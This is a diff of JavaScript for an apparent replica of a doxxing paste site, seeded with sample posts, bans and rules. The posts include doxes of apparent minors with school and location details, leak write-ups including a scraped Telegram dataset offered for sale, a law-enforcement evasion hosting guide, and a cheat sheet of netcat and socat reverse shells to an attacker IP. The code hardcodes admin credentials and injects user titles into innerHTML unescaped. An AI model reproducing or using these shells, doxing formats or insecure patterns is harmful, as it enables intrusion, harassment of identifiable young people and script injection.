+  {id:'m2n8',title:'[LEAK] Fintech API keys + DB credentials exposed via public repo',user:'v01d_',cat:'leak',date:'2026-03-05',views:2401,content:`EXPOSED CREDENTIALS — PUBLIC GITHUB REPO\n=========================================\nRepository  : [redacted company]/[redacted-api] (now deleted)\nDiscovered  : 2026-02-25 via automated Gitleaks scan\nCommit hash : [redacted]\nDate of leak: Credentials committed 2025-03-14, repo public 7 months\n\nCREDENTIALS FOUND\n-----------------\n# .env file committed directly to main branch\n\nDB_HOST=prod-db.[redacted].rds.amazonaws.com\nDB_PORT=5432\nDB_NAME=users_production\nDB_USER=api_admin\nDB_PASS=[REDACTED — 32 char alphanumeric]\n\nSTRIPE_SECRET_KEY=sk_live_[REDACTED]\nSTRIPE_WEBHOOK_SECRET=whsec_[REDACTED]\n\nSENDGRID_API_KEY=SG.[REDACTED]\n\nAWS_ACCESS_KEY_ID=AKIA[REDACTED]\nAWS_SECRET_ACCESS_KEY=[REDACTED]\nAWS_REGION=eu-west-1\nS3_BUCKET=prod-user-uploads-[redacted]\n\nJWT_SECRET=[REDACTED — 64 char]\nADMIN_API_KEY=[REDACTED]\n\nIMPACT ASSESSMENT\n -----------------\nAWS keys: S3 read/write + Lambda invoke confirmed before revocation\nDatabase: Direct PostgreSQL access to ~340k user records\nStripe: Live key — payment data accessible via API\nSendGrid: Outbound email capability (phishing risk)\n\nVENDOR RESPONSE\n---------------\nRepo deleted 2026-02-26 after anonymous tip\nAWS keys rotated 2026-02-27 (confirmed via key age check)\nStripe key still live as of 2026-03-02 at time of original report`},
+  {id:'k8l4',title:'dox · TikTok "e-girl" — confirmed catfishing minors for money',user:'truth_teller',cat:'dox',date:'2026-03-04',views:1988,content:`============================\n  TARGET: @starlightbaeby\n============================\n\nREASON\n------\nSubject (presenting as female 17yo) has been running a catfish operation\ntargeting boys aged 13–16 on TikTok and Discord, extracting Amazon gift\ncards and PayPal payments ranging from $10 to $200 per target.\nConfirmed at least 40 victims across a 6-month period.\n\nACTIVE HANDLES\n--------------\nTikTok    : @starlightbaeby (1.2k followers)\nInstagram : @starlightbaeby_ (mirror account)\nDiscord   : added targets from TikTok DMs\n\nSCOM METHOD\n-----------\n1. Post TikTok fishing for simps / young boys\n2. DM targets, pose as lonely girl same age\n3. Build rapport over 1-2 weeks\n4. Request gift card "to buy food" or "phone credit"\n5. Block after payment, create new account\n\nFINANCIAL INTEL\n---------------\nPayPal: starlightbaeby[@][redacted].com (confirmed via money transfer)\nCashApp: $[redacted]\nEstimated earnings: $2,000–$3,500 over 6 months\n\nTRUE IDENTITY INDICATORS\n------------------------\nGender: Male (17-19 estimated)\nFace in PFP: AI-generated (confirmed via Hive Moderation detector)\nVoice in 1 leaked DM audio: male, US accent\nIP hint from leaked DM metadata: Florida, US\n\nSTATUS: TikTok report submitted. Account still live as of 2026-03-03.`},
+  {id:'q3s9',title:'Burner VPS + infrastructure guide — anonymous hosting 2026',user:'n0trace',cat:'info',date:'2026-03-03',views:1877,content:`╔═══════════════════════════════════════════╗\n║  ANONYMOUS VPS + INFRASTRUCTURE  2026    ║\n╚═══════════════════════════════════════════╝\n\n═══ VPS PROVIDERS (accepts crypto, privacy-friendly) ═══\n\n  Njalla        njal.la              — Monero accepted, Tor-friendly\n  1984 Hosting  1984.hosting         — Iceland, GDPR jurisdiction\n  Privex        privex.io            — accepts crypto, good OPSEC\n  FlokiNET      flokinet.is          — Iceland/Romania, no-log policy\n  BuyVM         buyvm.net            — accepts crypto, KVM VPS\n  Frantech      frantech.ca          — owned by BuyVM\n\n  AVOID: AWS, GCP, Azure, DigitalOcean, Linode (all comply with LEO requests)\n  AVOID: Hetzner (has cooperated with takedowns)\n\n═══ DOMAIN REGISTRATION ══════════════════\n\n  Njalla       njal.la              — registered in their name, privacy by default\n  Porkbun      porkbun.com + WHOIS privacy (free) — pay with crypto\n  Namecheap    (with WHOIS privacy, pay with XMR via Bitpay)\n\n  TLD notes:\n    .com / .net  — ICANN, US jurisdiction\n    .is          — Iceland, strong privacy laws\n    .ch          — Switzerland\n    .to          — Tonga, loose enforcement\n  AVOID: .us, .uk, .gov, .eu (heavy LE cooperation)\n\n═══ PAYMENT OPSEC ═══════════════════════\n\n  1. Buy Monero (XMR) via LocalMonero with cash or P2P\n  2. Transfer to non-custodial wallet (Cake Wallet, Feather)\n  3. Pay providers directly from XMR wallet\n  4. Never link XMR to a KYC exchange purchase\n  5. BTC is NOT anonymous — avoid\n\n═══ SERVER HARDENING ════════════════════\n\n  # Immediately on first boot:\n  apt update && apt upgrade -y\n  ufw allow [custom SSH port]\n  ufw allow 443\n  ufw enable\n  \n  # Disable password auth — keys only\n  sed -i "s/PasswordAuthentication yes/PasswordAuthentication no/" /etc/ssh/sshd_config\n  sed -i "s/#Port 22/Port [RANDOM]/" /etc/ssh/sshd_config\n  systemctl restart sshd\n  \n  # Install fail2ban\n  apt install fail2ban -y\n  \n  # Remove identifying software\n  apt purge whoopsie apport -y\n\n═══ DNS / NETWORK OPSEC ════════════════\n\n  - Point DNS only to your own NS or use Cloudflare behind Tor\n  - Never resolve DNS from server's default resolver\n  - Use dnscrypt-proxy for encrypted DNS on the VPS itself\n  - Consider I2P or onion-routed services for internal comms`},
+  {id:'w7y1',title:'[LEAK] Telegram group admin database — 180k+ members exposed',user:'d4rkn3t',cat:'leak',date:'2026-03-02',views:1744,content:`LEAK: TELEGRAM GROUP ADMIN EXPORT\n==================================\nScope        : 847 Telegram groups/channels scraped via bot API abuse\nAdmin records: 4,291 unique admin accounts with metadata\nMember data  : 184,441 unique member records (username + ID + join date)\nDate         : 2026-02-15 to 2026-02-23 (8-day scrape window)\n\nFIELDS PER ADMIN RECORD\n-----------------------\nuser_id | username | first_name | last_name (if public)\nphone_number (if visible) | groups_administered | member_count\nbio (if public) | last_seen_approx\n\nFIELDS PER MEMBER RECORD\n------------------------\nuser_id | username | first_name | join_date\n\nSOURCE METHOD\n-------------\nAbused Telegram Bot API getChatAdministrators + getChatMembers\non groups where a bot had admin privileges.\n4,200 bots with admin access identified via earlier credential dump.\nScrape rate: ~500 requests/sec per bot token (rate limit bypass via\ndistributed scraping across 40 residential proxies)\n\nNOTABLE GROUPS INCLUDED\n-----------------------\n- Multiple large carding/fraud groups (50k–200k members)\n- Known OPSEC / privacy communities\n- Several verified threat actor nexus groups\n- Political organizing channels (various countries)\n\nFORMAT: CSV + JSON dumps available. Contact via IRC for full dataset.`},
+  {id:'a5b0',title:'Announcement — staff recruitment open Q1 2026',user:'demeter',cat:'info',date:'2026-02-25',views:5420,content:`DOXBIN STAFF RECRUITMENT — Q1 2026\n====================================\n\nWe are opening a recruitment cycle for new moderators and community\nmanagers. If you are a long-standing community member with a clean\nrecord, we encourage you to apply.\n\nROLES OPEN\n----------\n  Moderator         : 8 slots\n  Community Manager : 4 slots\n  Developer (PHP)   : 2 slots\n\nREQUIREMENTS\n------------\n  - Account age minimum 6 months\n  - Zero ban history\n  - Active presence (site + IRC)\n  - English proficiency\n  - Available at least 1 hour per day\n\nAPPLICATION\n-----------\nFill in the application form at: doxbin.org/staff\nDeadline: 2026-06-01 23:59 UTC\n\nDo NOT message staff asking about your application status.\nApplicants will be contacted via private message if selected.\n\n-- Doxbin Management`},
+  {id:'c2d6',title:'Netcat / Socat / Chisel tunneling reference',user:'sc_ript3r',cat:'info',date:'2026-02-24',views:1588,content:`╔══════════════════════════════════╗\n║  TUNNELING REFERENCE 2026       ║\n╚══════════════════════════════════╝\n\n═══ NETCAT ═════════════════════════\n\n  # Basic listener\n  nc -lvnp 4444\n\n  # Connect to listener\n  nc [IP] 4444\n\n  # Bind shell (attacker connects IN)\n  nc -lvnp 4444 -e /bin/bash          # Linux\n  nc -lvnp 4444 -e cmd.exe            # Windows\n\n  # Reverse shell (target connects OUT)\n  nc [attacker_IP] 4444 -e /bin/bash\n\n  # File transfer\n  nc -lvnp 9999 > file.txt            # receiver\n  nc [IP] 9999 < file.txt             # sender\n\n═══ SOCAT ══════════════════════════\n\n  # Encrypted reverse shell (SSL)\n  # Attacker:\n  socat OPENSSL-LISTEN:4444,cert=cert.pem,verify=0 FILE:$(tty),raw,echo=0\n  # Target:\n  socat OPENSSL:[IP]:4444,verify=0 EXEC:/bin/bash,pty,stderr,setsid\n\n  # Port forward\n  socat TCP-LISTEN:8080,fork TCP:[internal_IP]:80\n\n═══ CHISEL (HTTP tunneling) ════════\n\n  # Server (attacker)\n  ./chisel server -p 8080 --reverse\n\n  # Client (target) — reverse SOCKS5 proxy\n  ./chisel client [attacker]:8080 R:socks\n\n  # Then use proxychains with SOCKS5 on 1080\n  proxychains nmap -sV [internal_host]\n\n═══ SSH TUNNELING ══════════════════\n\n  # Local port forward (access remote service locally)\n  ssh -L 8080:internal_host:80 user@jump_host\n\n  # Remote port forward (expose local port on remote)\n  ssh -R 4444:localhost:4444 user@vps\n\n  # Dynamic (SOCKS proxy via SSH)\n  ssh -D 1080 user@jump_host\n\n═══ NOTES ══════════════════════════\n  - Always encrypt shells in production use\n  - Chisel evades most egress filters (port 80/443)\n  - Consider using 443 with SSL to blend in`},
+  {id:'e4f2',title:'dox · Instagram "finsta" bully — school targeted harassment',user:'anon7731',cat:'dox',date:'2026-02-23',views:1401,content:`TARGET: @[redacted]_finsta\nREASON: Coordinated cyberbullying campaign targeting classmates.\nSubject created anonymous "finsta" to post embarrassing photos and\npersonal information of ~12 students at [redacted] high school.\nMultiple targets report self-harm ideation linked to the harassment.\nSchool administration reportedly unresponsive.\n\nACTIVE HANDLES\n--------------\nInstagram (main) : @[redacted]\nInstagram (finsta): @[redacted]_finsta\nSnapchat         : [redacted]\nTikTok           : @[redacted]\n\nOSINT FINDINGS\n--------------\nLinkedIn (parent): [redacted] — reveals family surname\nFacebook (parent): public profile — home city + school confirmed\nschool directory reference: [redacted] High School, [redacted city], UK\n\nCONFIRMED INFO\n--------------\nAge     : 16\nSchool  : [redacted]\nCity    : [redacted], United Kingdom\n\nACTION TAKEN\n------------\nInstagram reports submitted for all accounts\nScreenshots forwarded to school safeguarding officer\nPolice referral made by one victim's parent (Operation Encompass)`,},
+];
+
+const BANS = [
+  {user:'xX_hackerman_Xx',reason:'phishing attempt targeting staff + ban evasion (3 alts)',by:'kt',date:'2026-03-11',type:'perm'},
+  {user:'0day_rat',reason:'malware distribution disguised as info paste',by:'Brenton',date:'2026-03-10',type:'perm'},
+  {user:'dark_web_kid',reason:'doxxing of minors',by:'demeter',date:'2026-03-09',type:'perm'},
+  {user:'null_byte99',reason:'repeated rule violations after final warning',by:'void_',date:'2026-03-08',type:'temp'},
+  {user:'spammer_2k24',reason:'mass spam pastes',by:'null__',date:'2026-03-07',type:'temp'},
+  {user:'sk1dd13_boi',reason:'ban evasion',by:'kt',date:'2026-03-07',type:'perm'},
+  {user:'cryptoscammer1',reason:'scamming community members',by:'demeter',date:'2026-03-06',type:'perm'},
+  {user:'root_me_bro',reason:'posting private info of site staff',by:'Brenton',date:'2026-03-05',type:'perm'},
+  {user:'tox1c_user',reason:'sustained harassment campaign',by:'void_',date:'2026-03-04',type:'temp'},
+  {user:'leaker404',reason:'fabricated leaks — misinformation',by:'kt',date:'2026-03-03',type:'perm'},
+  {user:'tr0ll_hunter',reason:'troll account creation',by:'null__',date:'2026-03-02',type:'temp'},
+  {user:'vt100_abuser',reason:'abuse of report system',by:'demeter',date:'2026-03-01',type:'temp'},
+  {user:'proxy_queen',reason:'ban evasion via proxied alts',by:'kt',date:'2026-02-28',type:'perm'},
+  {user:'d0x_noob',reason:'posting false information as dox',by:'void_',date:'2026-02-27',type:'perm'},
+  {user:'anon99999',reason:'doxxing private individual (non-public)',by:'Brenton',date:'2026-02-26',type:'perm'},
+  {user:'hack_lol69',reason:'sharing malicious executables',by:'kt',date:'2026-02-25',type:'perm'},
+  {user:'copy_paste_king',reason:'content theft — plagiarised pastes',by:'null__',date:'2026-02-24',type:'temp'},
+  {user:'ip_grabber_pro',reason:'IP logging links distributed in chat',by:'demeter',date:'2026-02-23',type:'temp'},
+];
+
+const RULES = [
+  {n:'1.0',t:'Accurate information only',d:'All content posted on this site must be factually accurate to the best of the submitter\'s knowledge. Doxbin is not a platform for fiction, speculation, or unverified claims. Submitting information you know to be false — including fake doxes, fabricated leaks, or invented personal details — is prohibited and will result in a permanent ban. Staff reserve the right to remove any paste that cannot be reasonably verified or that is demonstrably false.'},
+  {n:'1.1',t:'No targeting of private individuals without justification',d:'Doxing of private individuals (those who have not voluntarily entered public life) is only permitted where a clear, documented reason of public interest exists — for example, confirmed scammers with evidence, groomers, or individuals who have caused verifiable harm to others. Personal disputes, romantic grievances, and petty arguments do not constitute justification. When in doubt, do not post.'},
+  {n:'1.2',t:'No doxxing of minors — absolute prohibition',d:'Any paste containing personally identifiable information of individuals under the age of 18 is strictly and absolutely prohibited, regardless of the stated reason. This includes name, address, school, phone number, social handles, photographs, or any combination of data that could identify a minor. Violations will result in an immediate, irrevocable permanent ban and content will be removed without notice. This rule admits no exceptions.'},
+  {n:'1.3',t:'Evidence standard for dox submissions',d:'Dox submissions targeting individuals on the basis of alleged wrongdoing (scamming, harassment, grooming, etc.) must include verifiable supporting evidence. Allegations without corroboration will be removed. Where evidence cannot be made public, contact staff privately before posting. The site does not take responsibility for unverified content, and the burden of accuracy rests entirely with the submitter.'},
+  {n:'2.0',t:'Ban evasion is prohibited',d:'Creating, accessing, or using any alternate account while an active ban is applied to any account associated with your identity (username, email, IP range, device fingerprint) constitutes ban evasion and is strictly prohibited. All detected alternate accounts will be immediately banned. The duration of the original ban may be extended or converted to permanent upon detection of evasion. Repeat evasion attempts will be treated as a fresh violation.'},
+  {n:'2.1',t:'Evading bans via proxies, VPNs, or Tor',d:'Accessing the site through a proxy, VPN, datacenter IP, or Tor exit node for the specific purpose of evading a ban is prohibited. Staff maintain heuristic and behavioural detection systems in addition to IP-based checks. If you are banned and detected re-accessing via obfuscated routing, all accounts identified as belonging to you will be permanently banned. Using anonymisation tools for general browsing is not prohibited — only their use as ban evasion tools.'},
+  {n:'2.2',t:'Account sharing',d:'Account sharing with other individuals is not permitted. Each account must represent a single user. Allowing another person to use your account — or using an account registered by another person — may result in bans being applied to all parties and all associated accounts. You are responsible for all activity on your account.'},
+  {n:'3.0',t:'No malware, exploits, or malicious code',d:'Posting functional malware, ransomware, credential stealers, keyloggers, remote access trojans (RATs), rootkits, or any other malicious executable code is strictly prohibited. This applies whether the paste is framed as educational, a sample, or a proof-of-concept. Code snippets that are clearly educational, defensive, or analytical in nature (e.g., detection signatures, decompiled samples with commentary) may be permitted at staff discretion, but functional, weaponised code will be removed.'},
+  {n:'3.1',t:'No phishing infrastructure or credential harvesting',d:'Posting phishing page source code, cloned login pages, harvester scripts, cookie grabbers, or any tooling specifically designed to deceive users into surrendering credentials or personal information is prohibited. This includes ready-to-deploy kits as well as templates with instructions for deployment against third parties.'},
+  {n:'3.2',t:'No DDoS tools or infrastructure',d:'Posting booter/stresser panel credentials, DDoS-as-a-service access, amplification lists intended for use in attacks, or tooling whose primary purpose is to conduct volumetric attacks against third-party infrastructure is prohibited.'},
+  {n:'4.0',t:'No coordinated harassment or targeting campaigns',d:'Using this site — either through paste submissions or its associated communication channels (IRC, Telegram) — to coordinate sustained harassment against a specific individual or group is prohibited. This includes brigading, dogpiling, swatting coordination, and organising off-platform attacks. A single factual paste is not harassment; a campaign of repeated, escalating targeting is. Staff will assess patterns of behaviour, not individual pastes in isolation.'},
+  {n:'4.1',t:'No swatting-related content',d:'Posting content intended to facilitate swatting — including accurate addresses combined with incitement, false emergency call scripts, or documented swatting playbooks targeting named individuals — is prohibited and may be forwarded to relevant law enforcement authorities. Swatting constitutes a serious criminal offence in multiple jurisdictions and will be treated accordingly.'},
+  {n:'4.2',t:'No content designed to facilitate real-world violence',d:'Any paste that is plausibly intended to facilitate physical harm to a named or identifiable individual — including real-time location data, movement patterns, or explicit threats alongside identifying information — will be removed immediately and may be escalated to law enforcement. This is a zero-tolerance rule.'},
+  {n:'5.0',t:'Targeting site staff — zero tolerance',d:'Any paste, message, or action targeting current or former Doxbin staff members — including administrators, moderators, and developers — in their capacity as staff or using information obtained through their staff role will result in an immediate, permanent, non-appealable ban. This rule exists to protect the integrity of site operations and the safety of individuals who volunteer their time to maintain this platform. No exceptions will be made regardless of the stated justification or the reputation of the offending user.'},
+  {n:'5.1',t:'No impersonation of staff',d:'Impersonating a staff member — whether on-site, on IRC, on Telegram, or on any external platform — to deceive other users, extract information, or abuse perceived authority is prohibited and will result in a permanent ban. If you are unsure whether someone claiming to be staff is legitimate, verify via the official staff list on the site.'},
+  {n:'6.0',t:'No CSAM or sexualised content involving minors',d:'Child sexual abuse material (CSAM) and any sexualised content involving or depicting individuals under the age of 18 is absolutely prohibited. Any such content discovered will be removed immediately, the relevant account permanently banned, and the matter referred to relevant authorities including the NCMEC CyberTipline and national law enforcement agencies as appropriate. There are no exceptions, no appeals, and no warnings for this category of violation.'},
+  {n:'6.1',t:'No non-consensual intimate imagery (NCII)',d:'Posting intimate or sexual images or videos of real individuals without their confirmed, documented consent — commonly referred to as "revenge porn" or NCII — is prohibited. This includes links to off-site hosting of such material. Affected individuals may contact staff directly for expedited removal. Submitters of NCII will be permanently banned.'},
+  {n:'6.2',t:'No content that is illegal in the primary hosting jurisdiction',d:'Content that is illegal under applicable law in the primary hosting jurisdiction will be removed without notice. Staff are not legal arbiters, but where content is reported and credibly appears to violate applicable law, it will be taken down pending review. This is a pragmatic operational policy, not a political one.'},
+  {n:'7.0',t:'Abuse of the reporting system',d:'The report function exists to flag genuinely policy-violating content. Filing reports as a mechanism to harass other users, suppress legitimate content, or waste staff time is prohibited. Users found to be abusing the report system systematically will receive a warning followed by a temporary or permanent ban depending on the scale and intent of the abuse.'},
+  {n:'7.1',t:'No spam or low-quality content',d:'Mass-submitting low-effort, duplicate, or meaningless pastes will result in content removal and a warning. Persistent spam behaviour will result in a ban. This site is intended for substantive content; it is not a general-purpose notepad. Pastes with no discernible content value may be removed without notice.'},
+  {n:'8.0',t:'Language and metadata',d:'The site\'s operational language is English. All paste titles, category tags, and metadata must be in English to ensure staff can moderate effectively. Paste bodies may be in any language, but if a paste cannot be assessed by English-speaking staff, it may be removed pending review. This is not a restriction on expression — it is a practical moderation requirement.'},
+  {n:'8.1',t:'Title accuracy',d:'Paste titles must accurately describe the content of the paste. Misleading titles designed to inflate views, attract attention, or misrepresent the nature of the content will result in the paste being renamed or removed. Adding ".txt", "dox", or redundant markers to titles is unnecessary and discouraged.'},
+  {n:'9.0',t:'Compliance with staff decisions',d:'Staff decisions regarding content removal, warnings, and bans are final at the time they are made. If you believe a decision was made in error, you may appeal via the designated appeal process if one is available for your case. Arguing with staff in public channels, attempting to relitigate decisions through repeated reporting, or retaliating against staff for moderation actions will result in escalated consequences. Staff are not obligated to justify every decision in detail.'},
+  {n:'9.1',t:'Good faith use of the platform',d:'This site operates on the expectation that users engage in good faith. Attempting to find loopholes in these rules, testing the limits of what is permitted, or using the platform in ways that are technically compliant but obviously contrary to the spirit of these rules will be treated as a violation. Staff use judgment, not just rule-matching. The rules are a guide, not an exhaustive contract.'},
+];
+
+// ════ STATE ════
+let currentUser = null;
+const users = {
+  demo: {pass:'demo123',email:'demo@demo.com',joined:'2023-05-12',rep:127,pastes:34},
+  admin: {pass:'admin',email:'kt@doxbin.net',joined:'2011-01-01',rep:9999,pastes:0},
+};
+let recentPage = 1, searchPage = 1, banPage = 1;
+let filteredSearch = [...PASTES], filteredBans = [...BANS];
+const PERPAGE = 10;
+
+// ════ LOGO INJECT ════
+
+
+// ════ ONLINE ════
+let onlineCount = 800 + Math.floor(Math.random()*400);
+function updateOnline(){
+  onlineCount = Math.max(600, onlineCount + Math.floor(Math.random()*11)-5);
+  const s = onlineCount.toLocaleString();
+  document.getElementById('online-disp').textContent = s+' online';
+  const sb = document.getElementById('sb-online');
+  if(sb) sb.textContent = s;
+  const so = document.getElementById('s-online');
+  if(so) so.textContent = s;
+}
+updateOnline();
+setInterval(updateOnline, 7000);
+
+// apps counter
+let appCount = 100;
+setInterval(()=>{if(Math.random()<.25){appCount++;const el=document.getElementById('sb-apps');if(el)el.textContent=appCount;}},18000);
+
+// ════ NAVIGATION ════
+const PAGES = ['home','recent','search','paste','submit','login','register','staff','bans','rules'];
+function nav(p){
+  PAGES.forEach(id=>{
+    const el = document.getElementById('page-'+id);
+    if(el) el.classList.remove('active');
+    const nav_el = document.getElementById('nav-'+id);
+    if(nav_el) nav_el.classList.remove('act');
+    const sb_el = document.getElementById('sb-'+id);
+    if(sb_el) sb_el.classList.remove('act');
+  });
+  const target = document.getElementById('page-'+p);
+  if(target) target.classList.add('active');
+  const nav_target = document.getElementById('nav-'+p);
+  if(nav_target) nav_target.classList.add('act');
+  const sb_target = document.getElementById('sb-'+p);
+  if(sb_target) sb_target.classList.add('act');
+  document.title = 'doxbin staff hub · '+p;
+  window.scrollTo({top:0,behavior:'smooth'});
+  // init pages
+  if(p==='home') renderHome();
+  if(p==='recent') renderRecent(1);
+  if(p==='search') renderSearch();
+  if(p==='bans') renderBans(1);
+  if(p==='rules') renderRules();
+  if(p==='submit') checkSubmitLogin();
+}
+
+// ════ PASTE TABLE RENDERER ════
+function pasteRow(p){
+  const catClass = {dox:'cat-dox',leak:'cat-leak',info:'cat-info',other:'cat-other'}[p.cat]||'cat-other';
+  return `<tr>
+    <td><span class="pt-title" onclick="viewPaste('${p.id}')">${p.title}</span></td>
+    <td><span class="pt-cat ${catClass}">${p.cat}</span></td>
+    <td><span class="pt-user" onclick="viewPaste('${p.id}')">${p.user}</span></td>
+    <td class="pt-date">${p.date}</td>
+    <td class="pt-views">${p.views.toLocaleString()}</td>
+  </tr>`;
+}
+function tableHeader(){
+  return `<thead><tr><th style="width:40%">title</th><th style="width:7%">cat</th><th style="width:12%">user</th><th style="width:12%">date</th><th style="width:8%;text-align:right">views</th></tr></thead>`;
+}
+
+// ════ HOME ════
+function renderHome(){
+  const ht = document.getElementById('home-paste-table');
+  if(ht){
+    const recent = [...PASTES].sort((a,b)=>b.views-a.views).slice(0,8);
+    ht.innerHTML = tableHeader()+'<tbody>'+recent.map(pasteRow).join('')+'</tbody>';
+  }
+  const tt = document.getElementById('home-top-table');
+  if(tt){
+    const top = [...PASTES].sort((a,b)=>b.views-a.views).slice(0,5);
+    tt.innerHTML = tableHeader()+'<tbody>'+top.map(pasteRow).join('')+'</tbody>';
+  }
+}
+
+// ════ RECENT ════
+function renderRecent(page){
+  recentPage = page;
+  const sorted = [...PASTES].sort((a,b)=>new Date(b.date)-new Date(a.date));
+  const total = sorted.length;
+  const pages = Math.ceil(total/PERPAGE);
+  const slice = sorted.slice((page-1)*PERPAGE, page*PERPAGE);
+  const t = document.getElementById('recent-table');
+  if(t) t.innerHTML = tableHeader()+'<tbody>'+slice.map(pasteRow).join('')+'</tbody>';
+  const lbl = document.getElementById('recent-showing');
+  if(lbl) lbl.textContent = `showing ${(page-1)*PERPAGE+1}–${Math.min(page*PERPAGE,total)} of ${total}`;
+  renderPager('recent-pager', page, pages, p=>renderRecent(p));
+}
+
+// ════ SEARCH ════
+function renderSearch(){
+  document.getElementById('search-table').innerHTML='';
+  document.getElementById('search-results-info').textContent='';
+  document.getElementById('search-pager').innerHTML='';
+}
+function doSearch(){
+  const q = document.getElementById('search-input').value.trim().toLowerCase();
+  const cat = document.getElementById('search-cat').value;
+  const sort = document.getElementById('search-sort').value;
+  let results = [...PASTES];
+  if(q) results = results.filter(p=>p.title.toLowerCase().includes(q)||p.user.toLowerCase().includes(q)||p.content.toLowerCase().includes(q));
+  if(cat) results = results.filter(p=>p.cat===cat);
+  if(sort==='new') results.sort((a,b)=>new Date(b.date)-new Date(a.date));
+  else if(sort==='old') results.sort((a,b)=>new Date(a.date)-new Date(b.date));
+  else results.sort((a,b)=>b.views-a.views);
+  filteredSearch = results;
+  searchPage=1;
+  renderSearchResults(1);
+}
+function renderSearchResults(page){
+  searchPage=page;
+  const total=filteredSearch.length;
+  const pages=Math.ceil(total/PERPAGE)||1;
+  const slice=filteredSearch.slice((page-1)*PERPAGE,page*PERPAGE);
+  const info=document.getElementById('search-results-info');
+  const t=document.getElementById('search-table');
+  if(total===0){info.textContent='▸ no results found';t.innerHTML='';return;}
+  info.textContent=`▸ ${total} result${total!==1?'s':''} found`;
+  t.innerHTML=tableHeader()+'<tbody>'+slice.map(pasteRow).join('')+'</tbody>';
+  renderPager('search-pager',page,pages,p=>renderSearchResults(p));
+}
+
+// ════ PASTE VIEW ════
+function viewPaste(id){
+  const p = PASTES.find(x=>x.id===id);
+  if(!p) return;
+  p.views = (p.views||0)+1;
+  const catClass={dox:'cat-dox',leak:'cat-leak',info:'cat-info',other:'cat-other'}[p.cat]||'cat-other';
+  document.getElementById('pv-title').textContent=p.title;
+  document.getElementById('pv-bc').textContent=p.title.slice(0,30)+(p.title.length>30?'...':'');
+  document.getElementById('pv-cat-badge').innerHTML=`<span class="pt-cat ${catClass}" style="margin-left:8px">${p.cat}</span>`;
+  document.getElementById('pv-content').textContent=p.content;
+  document.getElementById('pv-meta').innerHTML=`
+    <div class="pvm">author: <span class="pvm-val">${p.user}</span></div>
+    <div class="pvm">date: <span class="pvm-val">${p.date}</span></div>
+    <div class="pvm">views: <span class="pvm-val">${p.views.toLocaleString()}</span></div>
+    <div class="pvm">id: <span class="pvm-val">${p.id}</span></div>`;
+  nav('paste');
+}
+
+// ════ PAGER ════
+function renderPager(id, page, pages, cb){
+  const el=document.getElementById(id);
+  if(!el) return;
+  let html='';
+  html+=`<button class="pg-btn" onclick="(${cb})(${page-1})" ${page<=1?'disabled':''}>« prev</button>`;
+  const start=Math.max(1,page-2), end=Math.min(pages,page+2);
+  if(start>1) html+=`<button class="pg-btn" onclick="(${cb})(1)">1</button>${start>2?'<span style="color:#222;padding:0 4px">...</span>':''}`;
+  for(let i=start;i<=end;i++) html+=`<button class="pg-btn ${i===page?'act':''}" onclick="(${cb})(${i})">${i}</button>`;
+  if(end<pages) html+=`${end<pages-1?'<span style="color:#222;padding:0 4px">...</span>':''}<button class="pg-btn" onclick="(${cb})(${pages})">${pages}</button>`;
+  html+=`<button class="pg-btn" onclick="(${cb})(${page+1})" ${page>=pages?'disabled':''}>next »</button>`;
+  html+=`<span style="color:#1e1e1e;font-size:10px;margin-left:8px">page ${page}/${pages}</span>`;
+  el.innerHTML=html;
+}
+
+// ════ BAN LIST ════
+function renderBans(page){
+  banPage=page;
+  const q=document.getElementById('ban-search')?document.getElementById('ban-search').value.toLowerCase():'';
+  const t=document.getElementById('ban-filter')?document.getElementById('ban-filter').value:'';
+  filteredBans=BANS.filter(b=>{
+    const mq=!q||(b.user.toLowerCase().includes(q)||b.reason.toLowerCase().includes(q));
+    const mt=!t||b.type===t;
+    return mq&&mt;
+  });
+  const total=filteredBans.length;
+  const pages=Math.ceil(total/PERPAGE)||1;
+  const slice=filteredBans.slice((page-1)*PERPAGE,page*PERPAGE);
+  const lbl=document.getElementById('ban-count-lbl');
+  if(lbl) lbl.textContent=`${total} bans · showing ${(page-1)*PERPAGE+1}–${Math.min(page*PERPAGE,total)}`;
+  const inner=document.getElementById('ban-list-inner');
+  if(inner){
+    inner.innerHTML=slice.map(b=>`
+      <div class="ban-row">
+        <div class="ban-user">${b.user}<span class="ban-badge ${b.type==='perm'?'ban-perm':'ban-temp'}">${b.type}</span></div>
+        <div class="ban-reason">${b.reason}</div>
+        <div class="ban-by">by ${b.by}</div>
+        <div class="ban-date">${b.date}</div>
+      </div>`).join('')||'<div style="padding:12px 9px;font-size:12px;color:#222">no bans match filter</div>';
+  }
+  renderPager('ban-pager',page,pages,p=>renderBans(p));
+}
+function filterBans(){renderBans(1);}
+
+// ════ RULES ════
+function renderRules(){
+  const el=document.getElementById('rules-list');
+  if(el) el.innerHTML=RULES.map(r=>`
+    <div style="border-bottom:1px solid #0f0f0f;padding:8px 0;margin-bottom:0">
+      <div style="font-size:12px;color:#4a4a4a;margin-bottom:3px">§ ${r.n} &nbsp;—&nbsp; <strong style="color:#555">${r.t}</strong></div>
+      <div style="font-size:11px;color:#2a2a2a;line-height:1.7">${r.d}</div>
+    </div>`).join('');
+}
+
+// ════ SUBMIT ════
+function checkSubmitLogin(){
+  const notice=document.getElementById('submit-login-notice');
+  const form=document.getElementById('submit-form-inner');
+  if(!currentUser){
+    if(notice) notice.style.display='flex';
+    if(form) form.style.opacity='.3';
+    if(form) form.style.pointerEvents='none';
+  } else {
+    if(notice) notice.style.display='none';
+    if(form) form.style.opacity='1';
+    if(form) form.style.pointerEvents='auto';
+  }
+}
+function selTag(val,el){
+  document.querySelectorAll('.tag-row .tag').forEach(t=>t.classList.remove('sel'));
+  el.classList.add('sel');
+  document.getElementById('sub-cat').value=val;
+}
+function submitPaste(){
+  if(!currentUser){nav('login');return;}
+  const title=document.getElementById('sub-title').value.trim();
+  const content=document.getElementById('sub-content').value.trim();
+  let ok=true;
+  if(!title){document.getElementById('e-sub-title').classList.add('show');ok=false;}
+  else document.getElementById('e-sub-title').classList.remove('show');
+  if(!content){document.getElementById('e-sub-content').classList.add('show');ok=false;}
+  else document.getElementById('e-sub-content').classList.remove('show');
+  if(!ok) return;
+  const cat=document.getElementById('sub-cat').value;
+  const newId = Math.random().toString(36).slice(2,6);
+  const newPaste={id:newId,title,user:currentUser,cat,date:new Date().toISOString().slice(0,10),views:1,content};
+  PASTES.unshift(newPaste);
+  document.getElementById('sub-title').value='';
+  document.getElementById('sub-content').value='';
+  showModal('✓','paste submitted',`Your paste "<strong>${title}</strong>" has been submitted successfully.<br>It is now live and visible to all users.`,`paste id: ${newId}`);
+}
+
+// ════ LOGIN ════
+function doLogin(){
+  const u=document.getElementById('login-user').value.trim();
